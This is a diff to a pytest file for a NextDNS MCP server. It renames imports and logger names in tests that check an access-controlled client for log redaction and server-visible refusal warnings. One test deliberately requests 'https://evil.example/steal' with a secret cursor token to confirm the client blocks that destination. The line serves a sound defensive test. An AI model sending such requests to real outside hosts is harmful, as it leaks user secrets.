@@ -12,11 +12,11 @@ from unittest.mock import AsyncMock, MagicMock, patch
 import httpx
 import pytest
 
-from nextdns_mcp import client as client_module
+from nextdns_mcp import clients as client_module
 from nextdns_mcp import transport
-from nextdns_mcp.client import AccessControlledClient, AccessDeniedError, RawProbeTransport
+from nextdns_mcp.clients import AccessControlledClient, AccessDeniedError, RawProbeTransport
 from nextdns_mcp.config import configure_logging
-from nextdns_mcp.tools import logs as logs_module
+from nextdns_mcp.tools.logs import redirects as logs_redirects
 
 
 @pytest.fixture(autouse=True)
@@ -567,7 +567,7 @@ class TestAccessControlledClientRequestLogging:
         sensitive_query = "search=secret-search-term&device=secret-device-id&cursor=secret-cursor-token"
         request_url = f"/profiles/abc123/logs?{sensitive_query}"
 
-        with caplog.at_level(logging.DEBUG, logger="nextdns_mcp.client"):
+        with caplog.at_level(logging.DEBUG, logger="nextdns_mcp.clients"):
             async with AccessControlledClient(base_url="https://api.nextdns.io") as client:
                 await client.request("GET", request_url)
 
@@ -590,7 +590,7 @@ class TestAccessControlledClientRequestLogging:
         sensitive_query = "search=secret-search-term&device=secret-device-id&cursor=secret-cursor-token"
         request_url = f"/profiles/abc123/logs?{sensitive_query}"
 
-        with caplog.at_level(logging.DEBUG, logger="nextdns_mcp.client"):
+        with caplog.at_level(logging.DEBUG, logger="nextdns_mcp.clients"):
             async with AccessControlledClient(base_url="https://api.nextdns.io") as client:
                 await client.request("GET", request_url)
 
@@ -610,7 +610,7 @@ class TestAccessControlledClientRequestLogging:
         sensitive_query = "search=secret-search-term&device=secret-device-id"
         request_url = f"/profiles/abc.def/logs?{sensitive_query}"
 
-        with caplog.at_level(logging.DEBUG, logger="nextdns_mcp.client"):
+        with caplog.at_level(logging.DEBUG, logger="nextdns_mcp.clients"):
             async with AccessControlledClient(base_url="https://api.nextdns.io") as client:
                 with pytest.raises(AccessDeniedError) as exc_info:
                     await client.request("GET", request_url)
@@ -653,7 +653,7 @@ class TestAccessControlledClientRequestLogging:
 
         request_url = "/profiles?search=secret-search-term&device=secret-device-id"
 
-        with caplog.at_level(logging.DEBUG, logger="nextdns_mcp.client"):
+        with caplog.at_level(logging.DEBUG, logger="nextdns_mcp.clients"):
             async with AccessControlledClient(base_url="https://api.nextdns.io") as client:
                 with pytest.raises(AccessDeniedError) as exc_info:
                     await client.request(method, request_url)
@@ -860,7 +860,7 @@ class TestAccessControlledClientStreamLogging:
         stream_url = f"/profiles/abc123/logs/download?{sensitive_query}"
 
         with (
-            caplog.at_level(logging.DEBUG, logger="nextdns_mcp.client"),
+            caplog.at_level(logging.DEBUG, logger="nextdns_mcp.clients"),
             patch.object(httpx.AsyncClient, "send", new_callable=AsyncMock) as mock_send,
         ):
             mock_send.return_value = httpx.Response(200, content=b"date,time\n")
@@ -889,7 +889,7 @@ class TestAccessControlledClientStreamLogging:
         stream_url = "/profiles/abc123/logs/download?search=secret-search-term"
 
         with (
-            caplog.at_level(logging.DEBUG, logger="nextdns_mcp.client"),
+            caplog.at_level(logging.DEBUG, logger="nextdns_mcp.clients"),
             patch.object(httpx.AsyncClient, "send", new_callable=AsyncMock) as mock_send,
         ):
             mock_send.return_value = httpx.Response(200, content=b"date,time\n")
@@ -920,7 +920,7 @@ class TestRefusalPathsVisibleServerSide:
         """A per-profile read denial is a server-visible WARNING naming the profile id."""
         clean_env("NEXTDNS_READABLE_PROFILES", "xyz999")
 
-        with caplog.at_level(logging.INFO, logger="nextdns_mcp.client"):
+        with caplog.at_level(logging.INFO, logger="nextdns_mcp.clients"):
             async with AccessControlledClient(base_url="https://api.nextdns.io") as client:
                 with pytest.raises(AccessDeniedError) as exc_info:
                     await client.request("GET", "/profiles/abc123/logs?search=secret-search-term")
@@ -945,7 +945,7 @@ class TestRefusalPathsVisibleServerSide:
         clean_env("NEXTDNS_READABLE_PROFILES", "ALL")
         clean_env("NEXTDNS_READ_ONLY", "true")
 
-        with caplog.at_level(logging.INFO, logger="nextdns_mcp.client"):
+        with caplog.at_level(logging.INFO, logger="nextdns_mcp.clients"):
             async with AccessControlledClient(base_url="https://api.nextdns.io") as client:
                 with pytest.raises(AccessDeniedError) as exc_info:
                     await client.request("PATCH", "/profiles/abc123/settings?dry=1", json={"name": "Test"})
@@ -967,7 +967,7 @@ class TestRefusalPathsVisibleServerSide:
         """A blocked non-NextDNS destination is a server-visible WARNING naming the host only."""
         clean_env("NEXTDNS_READABLE_PROFILES", "ALL")
 
-        with caplog.at_level(logging.INFO, logger="nextdns_mcp.client"):
+        with caplog.at_level(logging.INFO, logger="nextdns_mcp.clients"):
             async with AccessControlledClient(base_url="https://api.nextdns.io") as client:
                 with pytest.raises(AccessDeniedError) as exc_info:
                     await client.request("GET", "https://evil.example/steal?cursor=secret-cursor-token")
@@ -1046,7 +1046,7 @@ class TestLibraryLoggerRedaction:
 
         path = str(tmp_path / "download.csv")
         with caplog.at_level(logging.INFO):
-            result = await logs_module._follow_redirects_to_tempfile(httpx.URL(signed_url), path)
+            result = await logs_redirects._follow_redirects_to_tempfile(httpx.URL(signed_url), path)
 
         assert result["content_type"] == "text/csv"
         assert result["row_count"] == 1
